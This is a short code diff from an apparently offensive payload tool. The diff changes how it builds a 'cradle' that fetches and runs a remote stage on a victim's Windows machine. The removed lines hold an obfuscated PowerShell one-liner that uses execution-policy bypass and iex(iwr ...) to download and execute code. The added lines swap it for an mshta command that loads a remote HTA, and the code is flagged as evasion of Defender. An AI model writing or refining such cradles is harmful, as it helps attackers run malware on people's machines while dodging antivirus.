@@ -468,18 +468,11 @@ def _apply_cradle_evasion():
         _remove_stage0()
 
     if _weapon_flags['defender']:
-        _remove_stage1_hta()
         _remove_loader_js()
         _remove_run_cmd()
-        if needs_stage0:
-            download_url = url.replace('stage1.ps1', 'stage0.ps1')
-        else:
-            download_url = url
-        new_line = (
-            'let PAYLOAD_COMMAND = '
-            f'`cmd /v:on /c "set p=power&!p!shell -w 1 -ep bypass -c '
-            f"iex((iwr '{download_url}').Content)" + '"`;'
-        )
+        _write_stage1_hta(url, needs_stage0)
+        hta_url = url.replace('stage1.ps1', 'stage1.hta')
+        new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
         _remove_run_cmd()
